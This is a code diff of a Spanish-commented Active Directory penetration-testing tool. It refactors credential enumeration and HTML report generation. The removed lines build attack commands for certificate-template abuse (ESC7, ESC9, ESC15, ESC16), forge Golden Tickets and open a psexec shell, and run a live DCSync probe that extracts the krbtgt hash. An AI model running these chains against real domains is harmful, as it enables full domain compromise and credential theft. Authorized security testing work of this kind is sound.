-                            "-user VICTIMA update   # ESC9 paso 1/3: necesitas CONTROL de una cuenta VICTIMA inscribible "
-                            "(GenericWrite/shadow). Antes 'certipy account ... -user VICTIMA read' APUNTA su UPN real; "
-                            "aquí pones su UPN = sAMAccountName del objetivo ('administrator', SIN @dominio)")
-                        res["next"].append(
-                            f"KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} -template {_tpl0}   # ESC9 "
-                            "paso 2/3: pide el cert COMO la víctima (UPN=administrator; el cert sale SIN SID) → "
-                            "administrator.pfx. Si no tienes su pass, antes 'certipy shadow ... -account VICTIMA auto' "
-                            "saca su TGT (VICTIMA.ccache)")
-                        res["next"].append(
-                            f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn VICTIMA@{domain} "
-                            f"-user VICTIMA update   # ESC9 paso 3/3: RESTAURA el UPN original de la víctima (¡no lo dejes "
-                            f"cambiado!), luego 'certipy auth -dc-ip {ip} -pfx administrator.pfx -username administrator "
-                            f"-domain {domain}' → hash NT de administrator (cadena MANUAL)")
-                    # G13: ESC15 — EKUwu (CVE-2024-49019): plantilla schema v1 con 'enrollee supplies subject'
-                    # en una CA SIN el parche de nov-2024. Se inyecta una Application Policy arbitraria con
-                    # '-application-policies' (UN guion, valor por nombre — verbatim de la wiki de certipy).
-                    # Escenario A: inyectas 'Client Authentication' + SAN administrator → cert directo.
-                    # Escenario B: inyectas 'Certificate Request Agent' y luego on-behalf-of (como ESC3).
-                    if "ESC15" in escs:
-                        res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
-                            f"-upn administrator@{domain} -sid DOMAIN_SID-500 -application-policies 'Client Authentication' "
-                            f"-dc-ip {ip}   # ESC15/EKUwu (CA SIN parche nov-2024) escenario A: inyecta la policy de auth "
-                            "cliente en la plantilla v1 + SAN administrator → administrator.pfx → 'certipy auth -pfx "
-                            f"administrator.pfx -dc-ip {ip}' (sustituye DOMAIN_SID por el SID real; paso MANUAL)")
-                        res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
-                            f"-application-policies 'Certificate Request Agent' -dc-ip {ip}   # ESC15 escenario B: inyecta "
-                            f"la policy de AGENTE → luego 'certipy req ... -template User -pfx {(u or 'user')}.pfx "
-                            f"-on-behalf-of '{_nb}\\administrator'' y 'certipy auth -pfx administrator.pfx' (cadena MANUAL)")
-                    # G14: ESC16 — la extensión de seguridad (SID) está desactivada en TODA la CA (no en una
-                    # plantilla): mismo flujo UPN-swap que ESC9 pero vale CUALQUIER plantilla de auth cliente.
-                    if "ESC16" in escs:
-                        res["next"].append(
-                            f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn administrator@{domain} "
-                            "-user VICTIMA update   # ESC16: la CA omite el SID en TODOS los certs → como ESC9 a nivel CA "
-                            "(cualquier plantilla de auth cliente, p.ej. 'User', sirve). Cadena: 'account ... -user VICTIMA read' "
-                            f"(apunta UPN) → este update → 'KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} "
-                            f"-template {_tpl0}' → 'account ... -upn VICTIMA@{domain} ... update' RESTAURA → 'certipy auth "
-                            f"-dc-ip {ip} -pfx administrator.pfx -username administrator -domain {domain}'. UPN COMPLETO "
-                            "('administrator@dominio', no pelado): el pelado dio constraint-violation en vivo (fluffy). "
-                            "Necesita control de una víctima inscribible (cadena MANUAL)")
-                    # ESC7 (+ G8 certsync): eres CA manager (ManageCA/ManageCertificates). Flujo
-                    # multi-paso con 'certipy ca' (add-officer → habilitar SubCA → pedir → aprobar tu
-                    # propia petición). Con la clave de la CA respaldada ('certipy ca -backup') puedes
-                    # forjar certs y volcar el NTDS completo SIN DRSUAPI con certsync (golden cert).
-                    # Todo activo/cualitativo → solo sugerencia, nunca encadenado.
-                    if "ESC7" in escs:
-                        res["next"].append(
-                            f"certipy ca -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ca {_ca0} "
-                            f"-add-officer {shlex.quote(u or 'user')}   # ESC7: eres CA manager — añádete officer, "
-                            "luego '-enable-template SubCA', 'certipy req ... -template SubCA' (dará denegado → saca "
-                            "el request ID), 'certipy ca ... -issue-request <ID>' y 'certipy req ... -retrieve <ID>' "
-                            "(cadena MANUAL)")
-                        res["next"].append(
-                            f"certipy ca -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ca {_ca0} -backup   "
-                            f"# ESC7 (G8): respalda cert+clave de la CA; con ellos, certsync -u {shlex.quote(u)} {shown_sec} "
-                            f"-d {domain} -dc-ip {ip} -dns-tcp vuelca TODO el NTDS forjando golden certs (sin DRSUAPI) "
-                            "— paso MANUAL/cualitativo")
-                elif re.search(r"Certificate Authorities", out or ""):
-                    res["findings"].append(("info", "AD CS presente (hay CA) pero 'certipy find -vulnerable' no marcó plantillas vulnerables evidentes"))
-                # G15: certipy find NO detecta ESC5/ESC10/ESC12/ESC14 (lo dice su propia doc): si hay CA,
-                # recuérdalo para revisarlos A MANO — son justo los que un 'certipy find' limpio NO descarta.
-                # Un SOLO next (no uno por ESC) para no inflar el informe. Se emite tanto si hubo plantillas
-                # vulnerables como si no, porque estos cuatro van por otra vía (registro/ACLs/atributos).
-                if escs or re.search(r"Certificate Authorities", out or ""):
-                    res["next"].append(
-                        f"# AD CS presente: 'certipy find' NO detecta ESC5/ESC10/ESC12/ESC14 — míralos A MANO. "
-                        f"ESC10 (registro del DC CertificateMappingMethods/StrongCertificateBindingEnforcement débil → "
-                        f"mismo UPN-swap que ESC9 pero auth Schannel: 'certipy auth -pfx X.pfx -dc-ip {ip} -ldap-shell'). "
-                        f"ESC5 (ACL escribible en objetos PKI: objeto-equipo de la CA, contenedor NTAuthCertificates → "
-                        f"control de la PKI; míralo con BloodHound/dacledit). ESC14 (escritura en altSecurityIdentities "
-                        f"de una víctima → mapeo explícito; mira ese atributo por LDAP/BloodHound, certipy no lo explota). "
-                        f"ESC12 (shell en el host de la CA: clave en YubiHSM + PIN en registro) (paso MANUAL)")
-            elif certipy and not domain:
-                res["next"].append(
-                    f"certipy find -u {shlex.quote(u)}@DOMINIO {certipy_shown_sec} -dc-ip {ip} -vulnerable -stdout   # "
-                    "AD CS: plantillas vulnerables (ESC1-8) — dominio aún no confirmado en este punto, sustituye DOMINIO")
-            else:
-                res["missing"].append("certipy")
-                # G3: sin certipy, pero con ldapsearch (dependencia ya existente) + dominio conocido
-                # → enum de plantillas AD CS por LDAP puro (ldapsearch + nxc -M adcs + msf
-                # ldap_esc_vulnerable_cert_finder). Solo SUGERENCIAS (texto), nada se ejecuta aquí.
-                if domain and have("ldapsearch"):
-                    res["next"].extend(_adcs_ldap_recon_cmds(ip, u, domain, shown_sec))
-            # ACLs de objetos de alto valor (dacledit -action read, impacket): SOLO LECTURA, no
-            # se parsea aquí (sería decodificar un SECURITY_DESCRIPTOR binario en Python puro,
-            # ver el comentario del DCSync-rights check justo abajo sobre por qué se evita) —
-            # se deja como sugerencia para que el operador lo mire a mano en los objetos de más
-            # valor (raíz del dominio, Domain Admins, krbtgt, AdminSDHolder): un GenericAll/
-            # WriteDACL/WriteOwner/GenericWrite ahí, en un trustee inesperado, es casi tan
-            # directo como un DCSync. Sintaxis confirmada en el código fuente de dacledit.py:
-            # 'read' es la acción por defecto, el objetivo va con -target/-target-dn.
-            if domain:
-                dom_dn = ",".join(f"DC={p}" for p in domain.split("."))
-                dacl_hs = "-hashes *** " if is_hash else ""
-                dacl_krb = "-k " if use_krb else ""
-                res["next"].append(
-                    f"{_impacket_suggest_bin('dacledit')} -target 'Domain Admins' {dacl_hs}{dacl_krb}{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
-                    f"-dc-ip {ip}   # ACL de 'Domain Admins' — repite cambiando -target por "
-                    f"'{dom_dn}' (raíz del dominio), 'krbtgt' y 'CN=AdminSDHolder,CN=System,{dom_dn}' — busca "
-                    "GenericAll/WriteDACL/WriteOwner/GenericWrite/AllExtendedRights en un trustee que no sea "
-                    "un grupo integrado (paso MANUAL, solo lectura)")
-                # BadSuccessor (dMSA, 2025): ¿algún trustee tiene en alguna OU los derechos para crear un
-                # dMSA (msDS-DelegatedManagedServiceAccount) que suplante a OTRA cuenta? Solo aplica con un
-                # DC Windows Server 2025 (esquema dMSA) — nxc igual enumera las OUs aunque no haya ninguno
-                # (confirmado en su código fuente, nxc/modules/badsuccessor.py: sigue aunque no encuentre
-                # un DC 2025, "Enumerate dMSA objects anyway"). Módulo de SOLO LECTURA (decodifica el
-                # SECURITY_DESCRIPTOR de cada OU, no escribe nada) — no reimplementado aquí (parsear ACLs
-                # binarios en Python puro es justo lo que se evita arriba con dacledit.py) — sugerencia
-                # MANUAL, no se ejecuta solo.
-                res["next"].append(
-                    f"nxc ldap {ip} {shown_auth} -M badsuccessor   "
-                    "# BadSuccessor (CVE pendiente, técnica 2025): ¿algún trustee puede crear un dMSA que "
-                    "suplante a otra cuenta en alguna OU? Solo explotable con un DC Windows Server 2025 — "
-                    "el propio módulo lo indica si no hay ninguno. Solo lectura (ACLs), paso MANUAL")
-            # DCSync-rights check: ¿tiene esta cuenta los derechos de replicación
-            # (DS-Replication-Get-Changes + -All) que hacen falta para un DCSync? En vez de
-            # parsear el ACL del dominio (SECURITY_DESCRIPTOR binario, caro de decodificar en
-            # Python puro), se comprueba el derecho DIRECTAMENTE intentando el propio DCSync —
-            # pero SOLO de la cuenta krbtgt (-just-dc-user), no el NTDS completo: es la MISMA
-            # diferencia cualitativa que ya separa LAPS/certipy (solo lectura puntual) del
-            # volcado de NTDS que palantir nunca encadena solo (ver comentario de certipy
-            # arriba) — aquí se confirma el derecho con UN hash,
-            # no se vacía el dominio entero. Sin derechos, secretsdump falla limpio
-            # (RPC_S_ACCESS_DENIED) y no imprime la línea de krbtgt.
-            secretsdump = _secretsdump_bin()
-            if secretsdump and domain:
-                # pass-the-hash: impacket-secretsdump hace 'options.hashes.split(":")' → EXIGE el
-                # formato 'LM:NT'. Se EJECUTABA '-hashes <NT>' SIN los dos puntos (visto en vivo en
-                # fluffy.htb/commands.log L1800) → ValueError "not enough values to unpack" y el probe
-                # de DCSync REVENTABA antes de conectar (fallo silencioso: parecía "sin DCSync" por
-                # argumento malformado, no por acceso denegado). Se paddea con el LM vacío igual que
-                # GetUserSPNs/GetNPUsers (ver _LM_HASH_EMPTY arriba).
-                # use_krb (NTLM restringido en el DC): mismo arreglo que GetUserSPNs/GetNPUsers arriba —
-                # sin '-k' aquí secretsdump negocia NTLM y falla, y el DCSync-check se reportaba en
-                # silencio como "sin derechos" (falso negativo) en vez de "no se pudo comprobar".
-                auth_s = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
-                real_target = f"{domain}/{u}:{'' if is_hash else (secret or '')}@{ip}"
-                shown_target = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{ip}"
-                shown_hs = "-hashes *** " if is_hash else ""   # misma convención que GetUserSPNs/GetNPUsers
-                shown_krb = "-k " if use_krb else ""
-                rc, out = _run_capture_retry(
-                    [secretsdump] + auth_s + ["-just-dc-user", "krbtgt", "-target-ip", ip, real_target],
-                    timeout=90, quiet=True)
-                krbtgt_hash = _secretsdump_hash(out, "krbtgt")
-                # El nombre MOSTRADO (step y next) es el MISMO binario ya resuelto arriba
-                # (`secretsdump`), no un "secretsdump.py" fijo — bug real confirmado por un
-                # operador en Kali: el paso que de verdad se ejecutó usa el binario correcto
-                # (impacket-secretsdump, ahí resuelto), pero el texto mostrado/sugerido decía
-                # siempre "secretsdump.py", un nombre que ese Kali no tiene instalado así.
-                _step(res, f"{secretsdump} {shown_hs}{shown_krb}-just-dc-user krbtgt -target-ip {ip} {shown_target}",
-                      bool(krbtgt_hash), mask(out),
-                      note="DCSync: ¿tiene esta credencial derechos de replicación (DS-Replication-Get-Changes"
-                           "[-All])? Solo se pide el hash de krbtgt (no el NTDS completo) para confirmar el "
-                           "derecho sin hacer el volcado masivo")
-                if krbtgt_hash:
-                    res["findings"].append(("critica",
-                        f"LDAP (cred {u}): ¡DCSync permitido! — se replicó la cuenta krbtgt con esta "
-                        f"credencial (-just-dc-user krbtgt, ejecutado arriba) y se recuperó su hash: "
-                        f"{krbtgt_hash}. Es la llave maestra del dominio → Golden Ticket (forja tickets "
-                        "para CUALQUIER usuario) o volcado COMPLETO de NTDS (paso MANUAL)"))
-                    res["next"].append(
-                        f"{secretsdump} {shown_hs}{shown_krb}-just-dc {shown_target}   # DCSync confirmado arriba: "
-                        "vuelca TODO NTDS (paso MANUAL de alto impacto, no se encadena solo)")
-                    # P7-A (operator-asked): el Golden Ticket es una cadena MANUAL completa — forjar →
-                    # usar — con el hash de krbtgt YA puesto. Antes solo se nombraba 'ticketer.py' sin el
-                    # comando entero; faltaban el SID del dominio (cómo sacarlo) y el paso de USAR el ticket.
-                    res["next"].append(
-                        f"impacket-lookupsid {shown_krb}{shown_target}   # saca el SID del dominio (1ª línea: "
-                        "'[*] Domain SID is: S-1-5-21-…') — ticketer lo necesita para forjar el ticket")
-                    res["next"].append(
-                        f"impacket-ticketer -nthash {krbtgt_hash} -domain-sid DOMAIN_SID -domain {domain} "
-                        "Administrator   # forja el Golden Ticket para 'Administrator' (sustituye DOMAIN_SID por "
-                        "el de lookupsid) → crea Administrator.ccache en el directorio actual")
-                    res["next"].append(
-                        f"KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass {domain}/Administrator@NETBIOS-DEL-DC.{domain}"
-                        f"   # usa el ticket forjado: shell en el DC por Kerberos (necesita el FQDN del DC en "
-                        f"/etc/hosts y el reloj sincronizado: sudo ntpdate {ip})")
-                else:
-                    # AD#4: ESTA credencial no hace DCSync (lo normal). Pero QUIÉN sí puede (derechos
-                    # de replicación en la raíz del dominio) es una vía directa a DA: si controlas —o
-                    # puedes controlar— uno de esos principals, es DCSync. Resolverlo exige leer el
-                    # nTSecurityDescriptor de la raíz (SD binario → no en Python puro, igual que
-                    # RBCD/ESC5): se delega la enumeración a BloodHound/daclread. Solo lectura; un
-                    # único next-step para no inflar el informe.
-                    if _add_once(res, "info",
-                                 f"AD (cred {u}): esta credencial NO tiene DCSync (probado arriba). Enumera QUIÉN sí "
-                                 "lo tiene (DS-Replication-Get-Changes[-All] en la raíz del dominio): si controlas o "
-                                 "puedes apropiarte de uno de esos principals, es DCSync → compromiso del dominio",
-                                 "dcsync-principals-enum", seen):
-                        res["next"].append(
-                            f"nxc ldap {ip} {shown_auth} -M daclread -o TARGET_DN={shlex.quote(base_dn.upper())} "
-                            "ACTION=read RIGHTS=DCSync   # ¿QUIÉN tiene derechos de replicación (DCSync) sobre la raíz "
-                            "del dominio? — principals no estándar ahí = vía a DA si los controlas (solo lectura)")
-                        res["next"].append(
-                            "# en BloodHound: 'Find Principals with DCSync Rights' (query preconstruida) — cruza el "
-                            "resultado con las cuentas que ya controlas o sobre las que tienes ACEs; si hay camino, "
-                            "'bloodyAD ... add dcsync ME' (si tienes WriteDacl sobre el dominio) o apodérate del principal")
-            elif secretsdump and not domain:
-                res["next"].append(
-                    f"{secretsdump} -just-dc-user krbtgt DOMINIO/{shlex.quote(u)}:*** @{ip}   # DCSync-rights "
-                    "check — dominio aún no confirmado en este punto, sustituye DOMINIO")
-            else:
-                res["missing"].append("impacket-secretsdump")
-            # adidnsdump: vuelca el DNS interno del dominio vía LDAP con la MISMA credencial —
-            # no depende de que la zona permita AXFR (fp_dns_nameservers sí, y suele fallar
-            # contra un DC bien configurado); con una cuenta de dominio cualquiera basta para
-            # leer los registros vía LDAP. Flags/formato de salida confirmados en el código
-            # fuente de adidnsdump (dnsdump.py): '-p' acepta contraseña O hash 'LM:NT', y
-            # vuelca a '--outfile' en 'type,name,value' (sin cabecera "éxito" parseable más
-            # allá de contar filas del CSV resultante).
-            adidnsdump = _adidnsdump_bin()
-            if adidnsdump and domain:
-                dns_outfile = str(base / "adidnsdump_records.csv") if base else "adidnsdump_records.csv"
-                adns_user = f"{domain}\\{u}"
-                adns_pw = f"{_LM_HASH_EMPTY}:{secret}" if is_hash else (secret or "")
-                _run_capture_retry(
-                    [adidnsdump, "-u", adns_user, "-p", adns_pw, "--outfile", dns_outfile, f"ldap://{ip}"],
-                    timeout=90, quiet=True)
-                dns_recs = []
-                try:
-                    with open(dns_outfile, encoding="utf-8") as fh:
-                        dns_recs = _parse_adidnsdump_csv(fh.read())
-                except OSError as _swallowed:
-                    _dbg('no pude leer el volcado DNS', _swallowed)
-                adns_shown = f"adidnsdump -u {shlex.quote(adns_user)} -p *** --outfile {dns_outfile} ldap://{ip}"
-                _step(res, adns_shown, bool(dns_recs), f"{len(dns_recs)} registro(s) en {dns_outfile}",
-                      note="DNS interno del dominio vía LDAP (no depende de AXFR) — equipos/servicios que ni "
-                           "nmap ni el footprint pasivo habían visto")
-                if dns_recs:
-                    sample = ", ".join(f"{t} {n}" for t, n, _v in dns_recs[:8])
-                    more = f" (+{len(dns_recs) - 8} más)" if len(dns_recs) > 8 else ""
-                    res["findings"].append(("info",
-                        f"LDAP (cred {u}): adidnsdump — {len(dns_recs)} registro(s) DNS interno(s) → {dns_outfile} — {sample}{more}"))
-            elif adidnsdump and not domain:
-                res["next"].append(
-                    f"adidnsdump -u DOMINIO\\\\{shlex.quote(u)} -p *** ldap://{ip}   # DNS interno vía LDAP — "
-                    "dominio aún no confirmado en este punto, sustituye DOMINIO")
-            else:
-                res["missing"].append("adidnsdump")
-            # Con UNA credencial de dominio válida, el siguiente paso de oro es BloodHound
-            # (rutas de ataque a Domain Admin). Credencial REAL rellenada ('shown_sec' respeta
-            # --hide-secrets): antes salía un '-p PASS' literal que no autenticaba (bug en vivo).
-            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec}{kb} --bloodhound -c All --dns-server {ip}   # recolecta para BloodHound (rutas a Domain Admin)")
-            # ldeep: volcado LDAP OFFLINE de un tiro (users/groups/deleg/gpo/trusts/adcs → ~40 JSON) sin
-            # neo4j — alternativa/complemento a BloodHound para labs sin GUI o para grep rápido (idea de linWinPwn).
-            _dom = domain or "DOMINIO"
-            _ldeep_out = str(base / "ldeep") if base else "ldeep_out"
-            res["next"].append(f"ldeep ldap -u {shlex.quote(u)} {shown_sec} -d {_dom} -s ldap://{ip} all {_ldeep_out}   # volcado LDAP OFFLINE completo (sin neo4j) — alternativa/complemento a BloodHound")
-            # SCCM/MECM: superficie de escalada/lateral muy común que el recon AD clásico ignora. Enum pasiva
-            # por LDAP (contenedor System Management); si aparece, sccmhunter enumera MPs/sitios (recon, no explota).
-            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec} -M sccm   # ¿SCCM/MECM en el dominio? enum pasiva (luego: sccmhunter find -u {shlex.quote(u)} {shown_sec} -d {_dom} -dc-ip {ip})")
-        # Binario de Certipy: en Kali el paquete 'certipy-ad' instala el comando 'certipy-ad'; por
-        # pip ('pip install certipy-ad') el comando queda como 'certipy'. Es el MISMO tool (ly4k).
-        # Los comandos certipy mostrados estaban hardcodeados como 'certipy ...', así que en una Kali
-        # con 'certipy-ad' el operador copiaba 'certipy find' → command not found (visto en vivo:
-        # fluffy usa certipy-ad). Se reescribe el binario MOSTRADO al que de verdad hay instalado,
-        # solo en los comandos pasteables (next, steps.cmd y los cmds adjuntos a hallazgos); las
-        # CLAVES de _cmd_for y el texto de los hallazgos se dejan intactos (quick_wins casa por ahí).
-        _has_certipy = (any("certipy" in n for n in res["next"])
-                        or any("certipy" in s.get("cmd", "") for s in res["steps"]))
-        if _has_certipy:
-            _cbin = certipy_bin()
-            _cname = os.path.basename(_cbin) if _cbin else "certipy-ad"
-            # solo binarios de la familia certipy real (certipy-ad); 'certipy' ya es correcto y un
-            # nombre de test tipo 'FAKE_CERTIPY' no debe disparar la reescritura.
-            if _cname != "certipy" and _cname.startswith("certipy"):
-                _crx = re.compile(r"\bcertipy\b(?!-ad)")   # no re-sufija 'certipy-ad' → 'certipy-ad-ad'
-                res["next"] = [_crx.sub(_cname, n) for n in res["next"]]
-                for _st in res["steps"]:
-                    if "certipy" in _st.get("cmd", ""):
-                        _st["cmd"] = _crx.sub(_cname, _st["cmd"])
-                for _k in res.get("_cmd_for", {}):
-                    res["_cmd_for"][_k] = [_crx.sub(_cname, c) for c in res["_cmd_for"][_k]]
+            _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen,
+                             domain, use_krb, base, sec_file, A, shown_sec, shown_auth, kb, mask)
+        _creds_enum_fix_certipy_bin(res)
     finally:
         if sec_file:
             try:
@@ -19939,11 +19988,24 @@ def _all_findings(services, host, footprints, vulns):
     return uniq
 
 
-def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts, extra_domain, when,
-               preliminary=False, no_fuzz=False, cves=None):
-    all_findings = _all_findings(services, host, footprints, vulns)
-    n_alta = sum(1 for s, _ in all_findings if s == "alta")
+HTML_LEGEND = (
+    '<div class="legend">'
+    '<span class="grp"><span class="glbl">severidad</span>'
+    '<span class="it"><span class="sw" style="background:var(--crit)"></span>crítica</span>'
+    '<span class="it"><span class="sw" style="background:var(--high)"></span>alta</span>'
+    '<span class="it"><span class="sw" style="background:var(--med)"></span>media</span>'
+    '<span class="it"><span class="sw" style="background:var(--info)"></span>info</span></span>'
+    '<span class="grp"><span class="glbl">confianza</span>'
+    '<span class="it"><span class="conf c-confirmado">CONFIRMADO</span> observado</span>'
+    '<span class="it"><span class="conf c-inferido">INFERIDO</span> deducido</span>'
+    '<span class="it"><span class="conf c-heuristico">HEURÍSTICO</span> a validar</span></span>'
+    '<span class="grp"><span class="glbl">comando</span>'
+    '<span class="it"><span class="dirigido">·dirigido</span> explota el hallazgo</span>'
+    '<span class="it"><span class="generico">·genérico</span> paso del protocolo</span></span>'
+    '</div>')
 
+
+def _html_actionable_block(all_findings):
     # Desglose por severidad (tira de pastillas de color bajo el título de Hallazgos): de un
     # vistazo cuántas críticas/altas/medias/info hay, sin tener que contar la lista a mano.
     sev_counts = {}
@@ -19968,8 +20030,14 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
         context_html = ('<details class="attempts" id="sec-context"><summary>Contexto e informativo '
                         f'({len(context)}) — exploits por versión (ruido alto), destacados NSE, notas</summary>'
                         f'<div class="body">{_html_findings_block(context)}</div></details>')
+    actionable_html = (_html_findings_block(actionable)
+                       or '<p class="miss">Sin hallazgos críticos ni altos — mira «Contexto» más abajo.</p>')
+    return sev_bar_html, len(actionable), actionable_html, context_html
 
+
+def _html_cards(services, footprints, all_findings):
     n_crit = sum(1 for s, _ in all_findings if s == "critica")
+    n_alta = sum(1 for s, _ in all_findings if s == "alta")
     n_protos = len(_group_footprints_by_protocol(footprints))
     _pt = _posture_score(all_findings)
     _band = (_pt["band"] or "").lower()
@@ -19990,7 +20058,10 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
     cards_html = "".join(
         f'<div class="card {cls}"><div class="n">{n}</div><div class="l">{_h(l)}</div>{meter}</div>'
         for l, n, cls, meter in cards)
+    return cards_html, _bandcol, _pt
 
+
+def _html_ports_table(services):
     rows = []
     for p in sorted(services, key=lambda x: (x["proto"], x["port"])):
         ver = version_str(p)
@@ -20006,9 +20077,11 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
             f'<td class="{st_cls}">{_h(st)}</td>'
             f'<td class="{cls}">{_h(p["name"] or "?")}</td>'
             f'<td>{_h(ver)}</td><td class="banner">{_h(p.get("banner",""))}</td></tr>')
-    ports_tbl = ('<table><tr><th>Puerto</th><th>Estado</th><th>Servicio</th><th>Versión</th><th>Banner</th></tr>'
-                 + "".join(rows) + "</table>")
+    return ('<table><tr><th>Puerto</th><th>Estado</th><th>Servicio</th><th>Versión</th><th>Banner</th></tr>'
+            + "".join(rows) + "</table>")
 
+
+def _html_footprint_sections(footprints):
     fp_html, fp_toc = [], []
     _seen_next = set()   # #37: colapsa next-steps casi-duplicados en TODO el cuerpo (1ª aparición gana)
     for i, g in enumerate(_group_footprints_by_protocol(footprints)):
@@ -20049,122 +20122,136 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
             f'<summary>{_h(g["title"])} <span class="tag">{pstr}</span>'
             f'<span class="pill">{pill}</span></summary>'
             f'<div class="body">{"".join(sub_blocks)}</div></details>')
+    return "".join(fp_html), fp_toc
 
-    host_html = ""
-    if host:
-        items = "".join(f"<h3>{_h(sid)}</h3><pre>{_h(txt)}</pre>" for sid, txt in host.items() if txt)
-        host_html = ('<details class="proto" id="sec-host"><summary>Scripts NSE de host '
-                     f'<span class="pill">{len(host)}</span></summary>'
-                     f'<div class="body">{items}</div></details>')
 
-    web_html = ""
-    if web_hits or vhosts:
-        parts = []
-        # Claves mixtas: int = puerto (Fase 6, vhost por defecto); str "fqdn:puerto" = Fase 7b
-        # (directorios de un vhost concreto). Se ordenan por str para no mezclar int+str.
-        for key, hits in sorted(web_hits.items(), key=lambda kv: str(kv[0])):
-            if not hits:
+def _html_host_scripts(host):
+    if not host:
+        return ""
+    items = "".join(f"<h3>{_h(sid)}</h3><pre>{_h(txt)}</pre>" for sid, txt in host.items() if txt)
+    return ('<details class="proto" id="sec-host"><summary>Scripts NSE de host '
+           f'<span class="pill">{len(host)}</span></summary>'
+           f'<div class="body">{items}</div></details>')
+
+
+def _html_web_fuzzing(web_hits, vhosts):
+    if not (web_hits or vhosts):
+        return ""
+    parts = []
+    # Claves mixtas: int = puerto (Fase 6, vhost por defecto); str "fqdn:puerto" = Fase 7b
+    # (directorios de un vhost concreto). Se ordenan por str para no mezclar int+str.
+    for key, hits in sorted(web_hits.items(), key=lambda kv: str(kv[0])):
+        if not hits:
+            continue
+        titulo = f"Puerto {key} — directorios" if isinstance(key, int) else f"vhost {_h(key)} — directorios"
+        _wh_rows = []
+        for h in sorted(hits, key=lambda x: -(x["length"] if isinstance(x.get("length"), int) else 0))[:80]:
+            _redir = f' <span class="miss">→ {_h(h["redir"])}</span>' if h.get("redir") else ""   # #1
+            _wh_rows.append(f'<tr><td class="p">{_h(h["status"])}</td><td>/{_h(h["path"])}{_redir}</td>'
+                            f'<td class="miss">{_fmt_size(h.get("length"))}</td></tr>')
+        parts.append(f"<h3>{titulo}</h3>"
+                     f"<table><tr><th>Código</th><th>Ruta</th><th>Tamaño</th></tr>{''.join(_wh_rows)}</table>")
+    # Fusiona por dominio antes de pintar: la Fase 7 puede añadir (dom, vh) DOS veces para el
+    # mismo dominio (pre-check de crt.sh + pasada con wordlist), lo que generaba dos tablas
+    # '<h3>vhosts (dom)</h3>' idénticas en cabecera (#1). Dedup de filas por (host, status, length).
+    _merged_vh = {}
+    for host_name, vh in vhosts:
+        _merged_vh.setdefault(host_name, []).extend(vh)
+    for host_name, vh in _merged_vh.items():
+        _seen_vh, _vrows = set(), []
+        for v in vh:
+            _k = (v.get("host"), v.get("status"), v.get("length"))
+            if _k in _seen_vh:
                 continue
-            titulo = f"Puerto {key} — directorios" if isinstance(key, int) else f"vhost {_h(key)} — directorios"
-            _wh_rows = []
-            for h in sorted(hits, key=lambda x: -(x["length"] if isinstance(x.get("length"), int) else 0))[:80]:
-                _redir = f' <span class="miss">→ {_h(h["redir"])}</span>' if h.get("redir") else ""   # #1
-                _wh_rows.append(f'<tr><td class="p">{_h(h["status"])}</td><td>/{_h(h["path"])}{_redir}</td>'
-                                f'<td class="miss">{_fmt_size(h.get("length"))}</td></tr>')
-            parts.append(f"<h3>{titulo}</h3>"
-                         f"<table><tr><th>Código</th><th>Ruta</th><th>Tamaño</th></tr>{''.join(_wh_rows)}</table>")
-        # Fusiona por dominio antes de pintar: la Fase 7 puede añadir (dom, vh) DOS veces para el
-        # mismo dominio (pre-check de crt.sh + pasada con wordlist), lo que generaba dos tablas
-        # '<h3>vhosts (dom)</h3>' idénticas en cabecera (#1). Dedup de filas por (host, status, length).
-        _merged_vh = {}
-        for host_name, vh in vhosts:
-            _merged_vh.setdefault(host_name, []).extend(vh)
-        for host_name, vh in _merged_vh.items():
-            _seen_vh, _vrows = set(), []
-            for v in vh:
-                _k = (v.get("host"), v.get("status"), v.get("length"))
-                if _k in _seen_vh:
-                    continue
-                _seen_vh.add(_k)
-                _vrows.append(f'<tr><td class="p">{_h(v["status"])}</td><td>{_h(v["host"])}</td>'
-                              f'<td class="miss">{_fmt_size(v.get("length"))}</td></tr>')
-            if _vrows:
-                parts.append(f"<h3>vhosts ({_h(host_name)})</h3>"
-                             f"<table><tr><th>Código</th><th>Host</th><th>Tamaño</th></tr>{''.join(_vrows)}</table>")
-        if parts:
-            web_html = ('<details class="proto" id="sec-web"><summary>Fuzzing web / vhosts</summary>'
-                        f'<div class="body">{"".join(parts)}</div></details>')
+            _seen_vh.add(_k)
+            _vrows.append(f'<tr><td class="p">{_h(v["status"])}</td><td>{_h(v["host"])}</td>'
+                          f'<td class="miss">{_fmt_size(v.get("length"))}</td></tr>')
+        if _vrows:
+            parts.append(f"<h3>vhosts ({_h(host_name)})</h3>"
+                         f"<table><tr><th>Código</th><th>Host</th><th>Tamaño</th></tr>{''.join(_vrows)}</table>")
+    if not parts:
+        return ""
+    return ('<details class="proto" id="sec-web"><summary>Fuzzing web / vhosts</summary>'
+           f'<div class="body">{"".join(parts)}</div></details>')
 
-    vuln_html = ""
+
+def _html_vuln_block(vulns):
     rows_v = [v for v in (vulns or []) if v["exploits"]]
-    if rows_v:
